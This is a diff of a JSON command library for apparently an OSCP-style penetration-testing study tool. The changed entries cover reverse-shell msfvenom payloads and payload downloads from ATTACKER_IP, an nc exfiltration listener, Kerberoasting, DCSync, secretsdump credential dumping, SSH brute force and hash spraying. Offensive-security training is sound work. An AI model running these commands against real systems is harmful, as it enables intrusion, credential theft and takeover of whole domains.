@@ -11689,12 +11689,14 @@
    {
     "cmd": "msfvenom -p linux/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f elf -o rev.elf",
     "explanation": "Build a Linux ELF payload to drop and execute, for when you cannot inject a one-liner",
-    "note": "Pairs with the plain nc listener above, not with multi/handler. Check the current exam restrictions on Metasploit yourself."
+    "note": "Pairs with the plain nc listener above, not with multi/handler. Check the current exam restrictions on Metasploit yourself.",
+    "env": "kali"
    },
    {
     "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f exe -o rev.exe",
     "explanation": "Build a Windows EXE payload to drop and execute",
-    "note": "Pairs with the plain nc listener above, not with multi/handler. An unmodified msfvenom EXE is heavily signatured and will often be deleted on write."
+    "note": "Pairs with the plain nc listener above, not with multi/handler. An unmodified msfvenom EXE is heavily signatured and will often be deleted on write.",
+    "env": "kali"
    }
   ],
   "seeAlso": null
@@ -12168,13 +12170,15 @@
     "cmd": "unshadow passwd shadow > unshadowed.txt && john unshadowed.txt --wordlist=/usr/share/wordlists/rockyou.txt",
     "section": "LOOT",
     "route": "Root",
-    "explanation": "[KALI] After copying passwd and shadow over - cracked passwords go into Loot"
+    "explanation": "After copying passwd and shadow over - cracked passwords go into Loot",
+    "env": "kali"
    },
    {
     "cmd": "nxc ssh $ALL_IPS -u '<USER>' -p '<PASS>' --continue-on-success",
     "section": "SPRAY",
     "route": "Root",
-    "explanation": "[KALI] Every password you found, across the other boxes"
+    "explanation": "Every password you found, across the other boxes",
+    "env": "kali"
    }
   ],
   "expected": "id prints uid=0(root) for the root state, or a normal uid plus groups for the user state. sudo -n true prints nothing (passwordless sudo exists) or 'a password is required'.",
@@ -12409,7 +12413,8 @@
    },
    {
     "cmd": "nxc ssh $ALL_IPS -u users.txt -p passwords.txt --continue-on-success",
-    "explanation": "Every user and password you have, against SSH on every standalone box. Build the two lists on the Loot page. Then go to Linux Privilege Escalation with whatever this turned up"
+    "explanation": "Every user and password you have, against SSH on every standalone box. Build the two lists on the Loot page. Then go to Linux Privilege Escalation with whatever this turned up",
+    "env": "kali"
    }
   ],
   "expected": "local.txt prints a 32-character hash. The history and config greps print lines with passwords or connection strings, or nothing. find prints paths of readable key and credential files.",
@@ -12576,8 +12581,9 @@
    },
    {
     "cmd": "cd ~/evil && sudo python3 -m http.server 80",
-    "explanation": "[KALI] ~/evil already holds linpeas.sh, winpeas.exe, nc.exe, mimikatz and the rest. Serve it; port 80 needs sudo",
-    "note": "Port 80 needs root on Kali, or pick a high port and change the URL in the download command to match."
+    "explanation": "~/evil already holds linpeas.sh, winpeas.exe, nc.exe, mimikatz and the rest. Serve it; port 80 needs sudo",
+    "note": "Port 80 needs root on Kali, or pick a high port and change the URL in the download command to match.",
+    "env": "kali"
    },
    {
     "cmd": "wget http://ATTACKER_IP/linpeas.sh -O /tmp/linpeas.sh && chmod +x /tmp/linpeas.sh && /tmp/linpeas.sh | tee /tmp/linpeas-output.txt",
@@ -12585,7 +12591,8 @@
    },
    {
     "cmd": "nc -lvnp 9001 > linpeas-output.txt",
-    "explanation": "[KALI, in ~/evil] Before the transfer: listen for the capture. Leave it running, then send from the target with the next step"
+    "explanation": "[KALI, in ~/evil] Before the transfer: listen for the capture. Leave it running, then send from the target with the next step",
+    "env": "kali"
    }
   ],
   "links": [
@@ -12723,7 +12730,8 @@
   "alternatives": [
    {
     "cmd": "peasread linpeas-output.txt --top 50 && xdg-open linpeas-output.html",
-    "explanation": "[KALI] The same read plus the fifty strongest red lines, and the offline HTML report in the browser"
+    "explanation": "The same read plus the fifty strongest red lines, and the offline HTML report in the browser",
+    "env": "kali"
    },
    {
     "cmd": "grep -nEi 'password|passwd|secret|key|token|\\.conf|\\.env|\\.git|backup|\\.bak' /tmp/linpeas-output.txt | head -40",
@@ -13470,8 +13478,9 @@
   "alternatives": [
    {
     "cmd": "mkdir -p /tmp/nfs && sudo mount -t nfs $IP:'<EXPORT>' /tmp/nfs && sudo chown root:root /tmp/nfs/bash && sudo chmod +s /tmp/nfs/bash",
-    "explanation": "[KALI] First, on the target as your user, copy its own /bin/bash into the export (a Kali bash often fails on the target's older glibc). Then on Kali, mount the export as root and make that copy root-owned and SUID. Back on the target: ./bash -p from the export path",
-    "note": "Runs on Kali, not the target. Create /tmp/nfs first, substitute the real export path for /share, and point it at the server's address. The SUID bit survives only if the export is not mounted nosuid on the target and really does carry no_root_squash - otherwise the file arrives owned by nobody and the whole thing fails silently."
+    "explanation": "First, on the target as your user, copy its own /bin/bash into the export (a Kali bash often fails on the target's older glibc). Then on Kali, mount the export as root and make that copy root-owned and SUID. Back on the target: ./bash -p from the export path",
+    "note": "Runs on Kali, not the target. Create /tmp/nfs first, substitute the real export path for /share, and point it at the server's address. The SUID bit survives only if the export is not mounted nosuid on the target and really does carry no_root_squash - otherwise the file arrives owned by nobody and the whole thing fails silently.",
+    "env": "kali"
    },
    {
     "cmd": "docker run -v /:/mnt --rm -it alpine chroot /mnt sh",
@@ -13502,8 +13511,9 @@
    },
    {
     "cmd": "ssh -L 8080:127.0.0.1:8080 user@$IP",
-    "explanation": "[KALI] SSH local forward: expose the target's internal port on your own loopback so your Kali tools can reach it. Change both port numbers to match what you found",
-    "note": "Runs on Kali and needs a real SSH credential. Without one, use chisel instead."
+    "explanation": "SSH local forward: expose the target's internal port on your own loopback so your Kali tools can reach it. Change both port numbers to match what you found",
+    "note": "Runs on Kali and needs a real SSH credential. Without one, use chisel instead.",
+    "env": "kali"
    }
   ],
   "links": [
@@ -13592,8 +13602,9 @@
    },
    {
     "cmd": "chisel server -p 8000 --reverse",
-    "explanation": "[KALI] Chisel server in reverse mode, for a target with no SSH credentials. Run this first and leave it running",
-    "note": "chisel is not in a stock Kali install, and the client and server versions must match or the handshake fails silently."
+    "explanation": "Chisel server in reverse mode, for a target with no SSH credentials. Run this first and leave it running",
+    "note": "chisel is not in a stock Kali install, and the client and server versions must match or the handshake fails silently.",
+    "env": "kali"
    },
    {
     "cmd": "./chisel client ATTACKER_IP:8000 R:8080:127.0.0.1:8080",
@@ -13720,11 +13731,13 @@
   "commands": [
    {
     "cmd": "cd ~/evil && wget -q https://github.com/DominicBreuker/pspy/releases/latest/download/pspy64 && wget -q https://github.com/DominicBreuker/pspy/releases/latest/download/pspy32 && ls -la pspy*",
-    "explanation": "[KALI, once] pspy is not part of Kali, so the transfer 404s until you fetch it. This puts pspy64 and pspy32 in ~/evil, the folder you serve tools from. Do it before the exam"
+    "explanation": "[KALI, once] pspy is not part of Kali, so the transfer 404s until you fetch it. This puts pspy64 and pspy32 in ~/evil, the folder you serve tools from. Do it before the exam",
+    "env": "kali"
    },
    {
     "cmd": "cd ~/evil && sudo python3 -m http.server 80",
-    "explanation": "[KALI] Serve the folder. Leave it running; the request log shows a 200 or a 404 for every fetch, which is how you tell a missing file from a blocked connection"
+    "explanation": "Serve the folder. Leave it running; the request log shows a 200 or a 404 for every fetch, which is how you tell a missing file from a blocked connection",
+    "env": "kali"
    },
    {
     "cmd": "uname -m; wget http://ATTACKER_IP/pspy64 -O /tmp/pspy && chmod +x /tmp/pspy && /tmp/pspy -pf -i 1000",
@@ -14879,8 +14892,9 @@
    },
    {
     "cmd": "hydra -l root -P /usr/share/wordlists/rockyou.txt ssh://$IP -t 5",
-    "explanation": "[KALI] Trigger a ban with repeated failed SSH logins, which is what makes Fail2ban run the action",
-    "note": "Runs from Kali and will ban your own address, which can cut off an SSH session you are relying on. Make sure you have another way back in first, and keep -t low rather than hammering the service."
+    "explanation": "Trigger a ban with repeated failed SSH logins, which is what makes Fail2ban run the action",
+    "note": "Runs from Kali and will ban your own address, which can cut off an SSH session you are relying on. Make sure you have another way back in first, and keep -t low rather than hammering the service.",
+    "env": "kali"
    },
    {
     "cmd": "/bin/bash -p",
@@ -15081,19 +15095,36 @@
   "commands": [
    {
     "cmd": "whoami /all",
-    "explanation": "Who you are, your groups AND your privileges in one command - SeImpersonatePrivilege is the one to spot. SeImpersonate → \"Token & privilege abuse (Potatoes)\", SeBackup → \"SeBackupPrivilege exploitation\", SeDebug → \"SeDebugPrivilege exploitation\", Backup Operators/DnsAdmins/Server Operators etc → \"Privileged group abuse\""
+    "explanation": "Who you are, your groups AND your privileges in one command. SeBackup → \"SeBackupPrivilege exploitation\", SeDebug → \"SeDebugPrivilege exploitation\", Backup Operators/DnsAdmins/Server Operators etc → \"Privileged group abuse\"",
+    "section": "WHO",
+    "callout": "SeImpersonatePrivilege Enabled → Token & privilege abuse (Potatoes): GodPotato / PrintSpoofer"
    },
    {
     "cmd": "systeminfo",
-    "explanation": "OS version, build and architecture, plus the installed hotfixes - the basis for any kernel path"
+    "explanation": "OS version, build and architecture, plus the installed hotfixes - the basis for any kernel path",
+    "section": "SYSTEM",
+    "accessNote": {
+     "winrm": "often denied over WinRM (network logon) - the lines above give the version and build"
+    }
    },
    {
-    "cmd": "net user && net localgroup administrators",
-    "explanation": "Local users and who is in the Administrators group"
+    "cmd": "cmd /c ver",
+    "explanation": "Windows version and build number - works over WinRM",
+    "section": "SYSTEM",
+    "fallback": true,
+    "useWhen": "systeminfo says Access denied - normal over WinRM (network logon)",
+    "preferOn": [
+     "winrm"
+    ]
    },
    {
-    "cmd": "tasklist /svc && netstat -ano",
-    "explanation": "Running processes with their services, and active connections with PIDs"
+    "cmd": "reg query \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\" /v ProductName",
+    "explanation": "Edition: Server 2019, Windows 10 Pro and so on",
+    "section": "SYSTEM",
+    "fallback": true,
+    "preferOn": [
+     "winrm"
+    ]
    }
   ],
   "links": [
@@ -15166,20 +15197,77 @@
   ],
   "alternatives": [
    {
-    "cmd": "Get-LocalGroupMember Administrators; Get-LocalGroup",
-    "explanation": "Who is already an administrator here, and which local groups exist - helpdesk, Backup Operators and Remote Management Users all matter"
-   },
-   {
-    "cmd": "Get-ItemProperty \"HKLM:\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Uninstall\\*\" | select displayname",
-    "explanation": "Installed software from the registry. Add the Wow6432Node path for 32-bit entries"
-   },
-   {
-    "cmd": "ipconfig /all && route print && arp -a",
-    "explanation": "Network config, routing table and ARP cache - other subnets to pivot into later"
+    "cmd": "reg query \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\" /v CurrentBuild",
+    "explanation": "Build number - match it against kernel exploit and patch tables",
+    "section": "SYSTEM",
+    "fallback": true,
+    "preferOn": [
+     "winrm"
+    ]
    },
    {
     "cmd": "wmic qfe list brief | findstr /i \"KB\"",
-    "explanation": "Installed hotfixes filtered to KB numbers - a quick patch-gap read"
+    "explanation": "Installed hotfixes filtered to KB numbers - a quick patch-gap read",
+    "section": "SYSTEM"
+   },
+   {
+    "cmd": "net user",
+    "explanation": "Local users",
+    "section": "USERS"
+   },
+   {
+    "cmd": "net localgroup administrators",
+    "explanation": "Who is already an administrator here",
+    "section": "USERS"
+   },
+   {
+    "cmd": "Get-LocalGroup",
+    "explanation": "Every local group - helpdesk, Backup Operators and Remote Management Users all matter",
+    "section": "USERS",
+    "shell": "ps"
+   },
+   {
+    "cmd": "net localgroup",
+    "explanation": "Every local group - helpdesk, Backup Operators and Remote Management Users all matter",
+    "section": "USERS",
+    "shell": "cmd"
+   },
+   {
+    "cmd": "tasklist /svc",
+    "explanation": "Running processes with their services",
+    "section": "PROCESSES"
+   },
+   {
+    "cmd": "netstat -ano",
+    "explanation": "Active connections and listeners with PIDs - a service on 127.0.0.1 only is a lead",
+    "section": "PROCESSES"
+   },
+   {
+    "cmd": "Get-ItemProperty \"HKLM:\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Uninstall\\*\" | select displayname",
+    "explanation": "Installed software from the registry. Add the Wow6432Node path for 32-bit entries",
+    "section": "SOFTWARE",
+    "shell": "ps"
+   },
+   {
+    "cmd": "reg query HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Uninstall /s /v DisplayName",
+    "explanation": "Installed software from the registry. Add the Wow6432Node path for 32-bit entries",
+    "section": "SOFTWARE",
+    "shell": "cmd"
+   },
+   {
+    "cmd": "ipconfig /all",
+    "explanation": "Network config - a second NIC is another subnet to pivot into",
+    "section": "NETWORK"
+   },
+   {
+    "cmd": "route print",
+    "explanation": "Routing table",
+    "section": "NETWORK"
+   },
+   {
+    "cmd": "arp -a",
+    "explanation": "ARP cache - hosts this box has talked to",
+    "section": "NETWORK"
    }
   ],
   "seeAlso": [
@@ -15239,6 +15327,17 @@
     "then": "Normal. Run winPEAS and read it with the reading card, then the vector cards in order",
     "next": "v3-sa-37"
    }
+  ],
+  "workflow": true,
+  "shells": [
+   {
+    "id": "ps",
+    "label": "PowerShell · evil-winrm"
+   },
+   {
+    "id": "cmd",
+    "label": "cmd · RDP / rev shell"
+   }
   ]
  },
  {
@@ -15268,18 +15367,24 @@
     "section": "CHECK",
     "route": "Not sure",
     "explanation": "Your account listed here but Medium in whoami = admin under UAC: pick Admin"
+   },
+   {
+    "cmd": "cmd /c \"dir /s /b C:\\Users\\local.txt C:\\Users\\proof.txt 2>nul\"",
+    "explanation": "Find the flag first - it is not always on your own Desktop. Searches every profile you can read; runs from cmd and from evil-winrm. Then type the path it prints",
+    "section": "FLAG",
+    "route": "Low-priv user"
    }
   ],
   "alternatives": [
    {
-    "cmd": "type %USERPROFILE%\\Desktop\\local.txt & whoami & hostname & ipconfig | findstr IPv4",
+    "cmd": "type \"<PATH>\" & whoami & hostname & ipconfig | findstr IPv4",
     "section": "FLAG",
     "route": "Low-priv user",
     "explanation": "local.txt in one screenshot with user, host and IP - before you try to escalate",
     "shell": "cmd"
    },
    {
-    "cmd": "type $env:USERPROFILE\\Desktop\\local.txt; whoami; hostname; ipconfig | findstr IPv4",
+    "cmd": "type \"<PATH>\"; whoami; hostname; ipconfig | findstr IPv4",
     "section": "FLAG",
     "route": "Low-priv user",
     "explanation": "local.txt in one screenshot with user, host and IP - before you try to escalate",
@@ -15335,7 +15440,8 @@
     "cmd": "impacket-psexec '<USER>':'<PASS>'@$IP",
     "section": "SHELL",
     "route": "Admin",
-    "explanation": "[KALI] With the admin's password: a SYSTEM shell over SMB, no UAC in the way"
+    "explanation": "With the admin's password: a SYSTEM shell over SMB, no UAC in the way",
+    "env": "kali"
    },
    {
     "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /cert:ignore /dynamic-resolution /drive:evil,/home/mark/evil",
@@ -15343,7 +15449,8 @@
     "route": "Admin",
     "fallback": true,
     "useWhen": "psexec is blocked - log in and right-click 'Run as administrator'",
-    "explanation": "[KALI] An RDP desktop gives you an elevated cmd with ~/evil mounted as \\\\tsclient\\evil"
+    "explanation": "An RDP desktop gives you an elevated cmd with ~/evil mounted as \\\\tsclient\\evil",
+    "env": "kali"
    },
    {
     "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig | findstr IPv4",
@@ -15363,7 +15470,8 @@
     "cmd": "impacket-secretsdump '<USER>':'<PASS>'@$IP",
     "section": "DUMP",
     "route": "Admin",
-    "explanation": "[KALI] SAM and LSA secrets in one go. Every hash goes into Loot"
+    "explanation": "SAM and LSA secrets in one go. Every hash goes into Loot",
+    "env": "kali"
    },
    {
     "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig | findstr IPv4",
@@ -15421,7 +15529,8 @@
     "cmd": "nxc smb $ALL_IPS -u Administrator -H '<NTHASH>' --local-auth --continue-on-success",
     "section": "SPRAY",
     "route": "SYSTEM",
-    "explanation": "[KALI] Reused local Administrator hashes are the cheapest next box"
+    "explanation": "Reused local Administrator hashes are the cheapest next box",
+    "env": "kali"
    }
   ],
   "expected": "whoami /all ends with a Mandatory Label line: Medium Mandatory Level = user, High = elevated admin, System = SYSTEM.",
@@ -15487,33 +15596,42 @@
     "cmd": "nxc smb $IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>'",
     "section": "CHECK",
     "route": "Not sure",
-    "explanation": "[KALI] [+] alone = valid domain user. (Pwn3d!) = local admin on this box"
+    "explanation": "[+] alone = valid domain user. (Pwn3d!) = local admin on this box",
+    "env": "kali"
    },
    {
     "cmd": "net rpc group members 'Domain Admins' -U '<DOMAIN>/<USER>%<PASS>' -S $DC_IP",
     "section": "CHECK",
     "route": "Not sure",
-    "explanation": "[KALI] Your user in the list = domain admin. Asked from Kali because net group /domain from an evil-winrm shell fails with 'System error 5' (the credential does not hop to the DC)"
-   }
-  ],
-  "alternatives": [
+    "explanation": "Your user in the list = domain admin. Asked from Kali because net group /domain from an evil-winrm shell fails with 'System error 5' (the credential does not hop to the DC)",
+    "env": "kali"
+   },
    {
     "cmd": "nxc smb $IP -u '<USER>' -p '<PASS>' --local-auth",
     "section": "CHECK",
     "route": "Not sure",
     "fallback": true,
     "useWhen": "the domain login fails - it may be a local account",
-    "explanation": "[KALI] Same check as a local account. (Pwn3d!) here = local admin with a local account"
+    "explanation": "Same check as a local account. (Pwn3d!) here = local admin with a local account",
+    "env": "kali"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "cmd /c \"dir /s /b C:\\Users\\local.txt C:\\Users\\proof.txt 2>nul\"",
+    "explanation": "Find the flag first - it is not always on your own Desktop. Searches every profile you can read; runs from cmd and from evil-winrm. Then type the path it prints",
+    "section": "FLAG",
+    "route": "Low-priv user"
    },
    {
-    "cmd": "type %USERPROFILE%\\Desktop\\local.txt & whoami & hostname & ipconfig | findstr IPv4",
+    "cmd": "type \"<PATH>\" & whoami & hostname & ipconfig | findstr IPv4",
     "section": "FLAG",
     "route": "Low-priv user",
     "explanation": "local.txt, in one screenshot with user, host and IP. Take it before you try to escalate",
     "shell": "cmd"
    },
    {
-    "cmd": "type $env:USERPROFILE\\Desktop\\local.txt; whoami; hostname; ipconfig | findstr IPv4",
+    "cmd": "type \"<PATH>\"; whoami; hostname; ipconfig | findstr IPv4",
     "section": "FLAG",
     "route": "Low-priv user",
     "explanation": "local.txt, in one screenshot with user, host and IP. Take it before you try to escalate",
@@ -15537,13 +15655,15 @@
     "cmd": "impacket-GetUserSPNs '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile kerb.txt",
     "section": "LOOT",
     "route": "Low-priv user",
-    "explanation": "[KALI] A domain user can Kerberoast. Crack with hashcat -m 13100 kerb.txt /usr/share/wordlists/rockyou.txt"
+    "explanation": "A domain user can Kerberoast. Crack with hashcat -m 13100 kerb.txt /usr/share/wordlists/rockyou.txt",
+    "env": "kali"
    },
    {
     "cmd": "bloodhound-python -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -ns $DC_IP -c All --zip",
     "section": "LOOT",
     "route": "Low-priv user",
-    "explanation": "[KALI] Map who can reach what before you grind privesc here - this user may already be admin somewhere else"
+    "explanation": "Map who can reach what before you grind privesc here - this user may already be admin somewhere else",
+    "env": "kali"
    },
    {
     "cmd": "certutil -urlcache -f http://ATTACKER_IP/winPEASx64.exe C:\\Windows\\Temp\\wp.exe && C:\\Windows\\Temp\\wp.exe quiet",
@@ -15581,7 +15701,8 @@
     "cmd": "impacket-psexec '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
     "section": "SHELL",
     "route": "Local admin",
-    "explanation": "[KALI] Local admin over SMB gives you a SYSTEM shell - no UAC in the way"
+    "explanation": "Local admin over SMB gives you a SYSTEM shell - no UAC in the way",
+    "env": "kali"
    },
    {
     "cmd": "impacket-wmiexec '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
@@ -15589,7 +15710,8 @@
     "route": "Local admin",
     "fallback": true,
     "useWhen": "psexec is caught by AV or service creation is blocked",
-    "explanation": "[KALI] Runs as your admin user instead of SYSTEM, but writes no service"
+    "explanation": "Runs as your admin user instead of SYSTEM, but writes no service",
+    "env": "kali"
    },
    {
     "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig | findstr IPv4",
@@ -15609,13 +15731,15 @@
     "cmd": "impacket-secretsdump '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
     "section": "DUMP",
     "route": "Local admin",
-    "explanation": "[KALI] SAM, LSA secrets and cached domain logons in one go. Every hash goes into Loot"
+    "explanation": "SAM, LSA secrets and cached domain logons in one go. Every hash goes into Loot",
+    "env": "kali"
    },
    {
     "cmd": "nxc smb $ALL_IPS -u Administrator -H '<NTHASH>' --local-auth --continue-on-success",
     "section": "SPRAY",
     "route": "Local admin",
-    "explanation": "[KALI] The local Administrator hash is often the same on every box in the set"
+    "explanation": "The local Administrator hash is often the same on every box in the set",
+    "env": "kali"
    },
    {
     "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig | findstr IPv4",
@@ -15673,13 +15797,15 @@
     "cmd": "nxc smb $ALL_IPS -u '<USER>' -H '<NTHASH>' -d '<DOMAIN>' --continue-on-success",
     "section": "SPRAY",
     "route": "SYSTEM",
-    "explanation": "[KALI] Every domain hash you dumped, across the set and at the DC"
+    "explanation": "Every domain hash you dumped, across the set and at the DC",
+    "env": "kali"
    },
    {
     "cmd": "impacket-secretsdump '<DOMAIN>'/'<USER>':'<PASS>'@$DC_IP -just-dc-ntlm",
     "section": "DUMP",
     "route": "Domain admin",
-    "explanation": "[KALI] DCSync: every domain hash from the DC, no shell needed"
+    "explanation": "DCSync: every domain hash from the DC, no shell needed",
+    "env": "kali"
    },
    {
     "cmd": "nxc smb $DC_IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --ntds",
@@ -15687,13 +15813,15 @@
     "route": "Domain admin",
     "fallback": true,
     "useWhen": "secretsdump's DCSync is refused",
-    "explanation": "[KALI] Pulls NTDS through a shadow copy instead"
+    "explanation": "Pulls NTDS through a shadow copy instead",
+    "env": "kali"
    },
    {
     "cmd": "impacket-psexec '<DOMAIN>'/'<USER>':'<PASS>'@$DC_IP",
     "section": "FLAG",
     "route": "Domain admin",
-    "explanation": "[KALI] SYSTEM shell on the DC, then: type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig - 20 points"
+    "explanation": "SYSTEM shell on the DC, then: type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig - 20 points",
+    "env": "kali"
    }
   ],
   "expected": "whoami /all names the account with its machine or domain prefix, lists its groups with the integrity label, and lists its privileges. nxc prints [+] for a valid login and appends (Pwn3d!) when the account is a local admin on that host.",
@@ -15775,48 +15903,74 @@
   "objective": "Take everything a user can take from this host and, if the account is a domain account, from the domain, then escalate on this host with the leads that produced.",
   "commands": [
    {
-    "cmd": "cmd /c \"type %USERPROFILE%\\Desktop\\local.txt & whoami & hostname & ipconfig\"",
-    "explanation": "Step one: local.txt scores now, as a user. Screenshot with whoami, hostname and the IP in one frame. Wrapped in cmd /c so it runs from cmd and from an evil-winrm / PowerShell prompt"
+    "cmd": "cmd /c \"dir /s /b C:\\Users\\local.txt C:\\Users\\proof.txt 2>nul\"",
+    "explanation": "Find the flag first - it is not always on your own Desktop. Searches every profile you can read; runs from cmd and from evil-winrm. Then type the path it prints",
+    "section": "ON THE BOX"
+   },
+   {
+    "cmd": "type \"<PATH>\"; whoami; hostname; ipconfig",
+    "explanation": "Local.txt scores now, as a user: flag, user, host and IP in one screenshot",
+    "section": "ON THE BOX",
+    "shell": "ps"
+   },
+   {
+    "cmd": "type \"<PATH>\" & whoami & hostname & ipconfig",
+    "explanation": "Local.txt scores now, as a user: flag, user, host and IP in one screenshot",
+    "section": "ON THE BOX",
+    "shell": "cmd"
    },
    {
     "cmd": "cmd /c \"cmdkey /list & dir /s /b C:\\Users\\*.txt C:\\Users\\*.xml C:\\Users\\*.kdbx C:\\Users\\*.config C:\\Users\\*.ps1 2>nul | findstr /v AppData\"",
-    "explanation": "Step two: what a user can read. Saved credentials, notes, configs, KeePass files and scripts in every profile you can open. This is where the next account is written down. Wrapped in cmd /c so it runs from cmd and from an evil-winrm / PowerShell prompt"
-   },
-   {
-    "cmd": "impacket-GetUserSPNs '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile kerb.txt",
-    "explanation": "Step three, DOMAIN user only: Kerberoast every service account. Runs from Kali, needs nothing on the box. Crack with hashcat -m 13100"
-   },
-   {
-    "cmd": "bloodhound-python -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -ns $DC_IP -c All --zip",
-    "explanation": "Step four, DOMAIN user only: collect as this user, Mark as Owned, Shortest Path from Owned Principals. The path to DA often starts at a plain user"
+    "explanation": "What a user can read. Saved credentials, notes, configs, KeePass files and scripts in every profile you can open. This is where the next account is written down. Wrapped in cmd /c so it runs from cmd and from an evil-winrm / PowerShell prompt",
+    "section": "ON THE BOX"
    }
   ],
   "alternatives": [
    {
-    "cmd": "nxc smb $ALL_IPS -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --continue-on-success",
-    "explanation": "DOMAIN user: a user with no rights here can be local admin on the next host. Spray the account across the set before escalating anywhere"
-   },
-   {
-    "cmd": "nxc smb $DC_IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --shares -M spider_plus",
-    "explanation": "DOMAIN user: SYSVOL, NETLOGON and every share the account can read, indexed. Scripts and GPP files there hold passwords"
-   },
-   {
-    "cmd": "impacket-GetNPUsers '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -format hashcat",
-    "explanation": "DOMAIN user: AS-REP roast every account without pre-auth, now that you can list users. hashcat -m 18200"
-   },
-   {
     "cmd": "whoami /priv",
     "explanation": "SeImpersonatePrivilege (service accounts, IIS, MSSQL): PrintSpoofer or GodPotato gives SYSTEM in one command - go to Windows Privilege Escalation now",
-    "env": "windows"
+    "section": "ON THE BOX"
    },
    {
     "cmd": "powershell -ep bypass -c \"iwr http://<KALI_IP>/winPEASx64.exe -o C:\\\\Users\\\\Public\\\\wp.exe; C:\\\\Users\\\\Public\\\\wp.exe quiet\"",
-    "explanation": "Then escalate here: winPEAS as the user, read it against the Windows Privilege Escalation tab. Services, scheduled tasks, AlwaysInstallElevated, unquoted paths",
-    "env": "windows"
+    "explanation": "Start winPEAS as the user and read it against the Windows Privilege Escalation tab while the Kali steps below run. Services, scheduled tasks, AlwaysInstallElevated, unquoted paths",
+    "section": "ON THE BOX"
+   },
+   {
+    "cmd": "nxc smb $ALL_IPS -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --continue-on-success",
+    "explanation": "A user with no rights here can be local admin on the next host. Spray the account across the set before escalating anywhere",
+    "section": "FROM KALI · domain user",
+    "env": "kali"
+   },
+   {
+    "cmd": "impacket-GetUserSPNs '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile kerb.txt",
+    "explanation": "Kerberoast every service account. Needs nothing on the box. Crack with hashcat -m 13100",
+    "section": "FROM KALI · domain user",
+    "env": "kali"
+   },
+   {
+    "cmd": "impacket-GetNPUsers '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -format hashcat",
+    "explanation": "AS-REP roast every account without pre-auth, now that you can list users. hashcat -m 18200",
+    "section": "FROM KALI · domain user",
+    "env": "kali"
+   },
+   {
+    "cmd": "nxc smb $DC_IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --shares -M spider_plus",
+    "explanation": "SYSVOL, NETLOGON and every share the account can read, indexed. Scripts and GPP files there hold passwords",
+    "section": "FROM KALI · domain user",
+    "env": "kali"
+   },
+   {
+    "cmd": "bloodhound-python -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -ns $DC_IP -c All --zip",
+    "explanation": "Collect as this user, Mark as Owned, Shortest Path from Owned Principals. The path to DA often starts at a plain user",
+    "section": "FROM KALI · domain user",
+    "env": "kali"
    },
    {
     "cmd": "evil-winrm -i $IP -u '<USER>' -p '<PASS>'",
-    "explanation": "A proper shell for a user in Remote Management Users, with upload and download built in - better than a reverse shell for the loot steps above"
+    "explanation": "A proper shell for a user in Remote Management Users, with upload and download built in - better than a reverse shell for the box steps above",
+    "section": "FROM KALI · domain user",
+    "env": "kali"
    }
   ],
   "expected": "local.txt prints as the user. cmdkey lists stored targets or says none. GetUserSPNs prints one $krb5tgs$ line per service account, or 'No entries found'. bloodhound-python writes a zip of JSON files. The spray prints [+] per host the account is valid on, (Pwn3d!) where it is admin.",
@@ -15869,7 +16023,17 @@
    "evil-winrm"
   ],
   "links": [],
-  "forRole": "ad"
+  "forRole": "ad",
+  "shells": [
+   {
+    "id": "ps",
+    "label": "PowerShell · evil-winrm"
+   },
+   {
+    "id": "cmd",
+    "label": "cmd · RDP / rev shell"
+   }
+  ]
  },
  {
   "id": "v3-sa-41",
@@ -16029,11 +16193,13 @@
    },
    {
     "cmd": "cd ~/evil && sudo python3 -m http.server 80",
-    "explanation": "On KALI, first terminal. certutil's ERROR_WINHTTP_CANNOT_CONNECT means this was not running. ~/evil already holds PrintSpoofer64.exe, GodPotato-NET4.exe and nc.exe"
+    "explanation": "On KALI, first terminal. certutil's ERROR_WINHTTP_CANNOT_CONNECT means this was not running. ~/evil already holds PrintSpoofer64.exe, GodPotato-NET4.exe and nc.exe",
+    "env": "kali"
    },
    {
     "cmd": "nc -lvnp 443",
-    "explanation": "On KALI, second terminal. The SYSTEM shell lands here"
+    "explanation": "On KALI, second terminal. The SYSTEM shell lands here",
+    "env": "kali"
    },
    {
     "cmd": "certutil -urlcache -f http://ATTACKER_IP/PrintSpoofer64.exe C:\\Windows\\Temp\\ps.exe && certutil -urlcache -f http://ATTACKER_IP/nc.exe C:\\Windows\\Temp\\nc.exe",
@@ -16165,7 +16331,8 @@
    },
    {
     "cmd": "impacket-secretsdump -sam sam.bak -system sys.bak LOCAL",
